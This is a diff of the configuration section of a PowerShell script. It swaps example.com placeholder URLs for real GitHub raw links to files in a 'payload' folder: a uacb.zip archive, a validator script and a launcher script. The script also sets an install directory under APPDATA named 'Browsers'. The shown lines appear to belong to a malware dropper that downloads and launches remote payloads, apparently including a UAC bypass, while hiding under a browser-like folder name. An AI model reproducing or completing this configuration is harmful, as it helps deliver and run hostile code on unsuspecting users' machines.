@@ -8,9 +8,9 @@ $ErrorActionPreference = "Stop"
 # CONFIGURATION
 # ==========================================
 
-$global:target_url = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/browsers/sysf.zip"
-$global:validator_url = "https://example.com/validator.ps1"
-$global:luncher_url = "https://example.com/launcher.ps1"
+$global:target_url = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/uacb.zip"
+$global:validator_url = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/validator.ps1"
+$global:luncher_url = "https://raw.githubusercontent.com/IzanamiiDevv/kvtzye/refs/heads/main/payload/launcher.ps1"
 
 $global:TargetDir = Join-Path $env:APPDATA "Browsers"
 
